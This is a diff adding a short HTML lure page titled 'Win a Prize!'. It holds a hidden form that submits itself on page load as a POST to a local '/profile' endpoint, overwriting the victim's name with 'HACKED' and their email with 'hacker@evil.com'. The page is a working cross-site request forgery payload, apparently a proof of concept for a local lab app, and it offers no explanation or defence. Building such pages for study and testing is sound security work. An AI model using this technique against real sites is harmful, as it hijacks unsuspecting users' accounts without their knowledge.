@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html>
+<head><title>Win a Prize!</title></head>
+<body>
+  <h1>Click here to win a free laptop!</h1>
+  <form id="csrf" method="POST"
+    action="http://127.0.0.1:5001/profile">
+    <input type="hidden" name="name" value="HACKED">
+    <input type="hidden" name="email" value="hacker@evil.com">
+  </form>
+  <script>document.getElementById('csrf').submit();</script>
+</body>
+</html>
